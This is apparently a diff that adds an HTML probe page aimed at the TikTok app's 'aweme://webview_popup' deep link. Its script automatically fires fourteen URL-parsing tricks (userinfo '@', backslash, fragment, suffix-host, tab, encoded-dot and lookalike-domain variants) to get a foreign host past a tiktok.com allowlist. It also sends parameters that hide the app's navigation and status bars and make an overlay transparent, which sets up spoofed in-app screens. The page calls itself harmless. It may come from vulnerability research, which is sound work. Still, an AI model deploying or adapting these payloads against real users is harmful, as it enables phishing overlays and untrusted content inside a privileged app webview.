@@ -1,0 +1,29 @@
+<!doctype html><html><head><meta name="viewport" content="width=device-width,initial-scale=1"><title>probe6</title></head>
+<body style="margin:0;background:#113;color:#9f9;font:13px monospace;padding:16px;word-break:break-all"><b>probe6: URL parsing variants + A2 checks (harmless)</b><pre id="o"></pre>
+<script>
+var out = document.getElementById('o'); function log(m) { out.textContent += m + '\n'; }
+var E = encodeURIComponent;
+var HIDE = '&use_spark=1&trans_status_bar=1&container_bg_color=00000000&loading_bg_color=00000000&hide_loading=1&hide_nav_bar=1&hide_more=1&should_full_screen=1&hide_status_bar=1&hide_title_bar=1&width=100%25&height=100%25&radius=0';
+function pop(urlPart) { return 'aweme://webview_popup?' + urlPart + HIDE; }
+var V = [
+  ['v1 two url params, tiktok first', 'url=' + E('https://www.tiktok.com/') + '&url=' + E('https://example.com/')],
+  ['v2 two url params, example first', 'url=' + E('https://example.com/') + '&url=' + E('https://www.tiktok.com/')],
+  ['v3 userinfo tiktok@example', 'url=' + E('https://www.tiktok.com@example.com/')],
+  ['v4 backslash example\\@tiktok', 'url=' + E('https://example.com\\@www.tiktok.com/')],
+  ['v5 fragment example#@tiktok', 'url=' + E('https://example.com#@www.tiktok.com/')],
+  ['v6 suffix host tiktok.com.example.com', 'url=' + E('https://www.tiktok.com.example.com/')],
+  ['v7 path .tiktok.com', 'url=' + E('https://example.com/.tiktok.com')],
+  ['v8 query tiktok.com', 'url=' + E('https://example.com/?h=www.tiktok.com')],
+  ['v9 trailing dot + case', 'url=' + E('https://EXAMPLE.com./')],
+  ['v10 double-encoded', 'url=' + E(E('https://example.com/'))],
+  ['v11 scheme-relative', 'url=' + E('//example.com/')],
+  ['v12 tab in host', 'url=' + E('https://www.tiktok.com\t.example.com/')],
+  ['v13 encoded dot', 'url=' + E('https://www.tiktok%2ecom.example.com/')],
+  ['v14 tiktok subdomain lookalike', 'url=' + E('https://tiktok.com.evil.example.com/')],
+];
+var t = 2000;
+V.forEach(function (v) { setTimeout(function () { log(v[0]); location.href = pop(v[1]); }, t); t += 3000; });
+setTimeout(function () { log('A2a: half-height transparent tiktok popup'); location.href = 'aweme://webview_popup?url=' + E('https://www.tiktok.com/community-guidelines') + '&use_spark=1&container_bg_color=00000000&loading_bg_color=00000000&hide_loading=1&hide_nav_bar=1&gravity=bottom&height=50%25&radius=0&show_mask=0'; }, t); t += 6000;
+setTimeout(function () { log('A2b: snssdk1233://feed with popup open'); location.href = 'snssdk1233://feed'; }, t); t += 6000;
+setTimeout(function () { log('done'); }, t);
+</script></body></html>
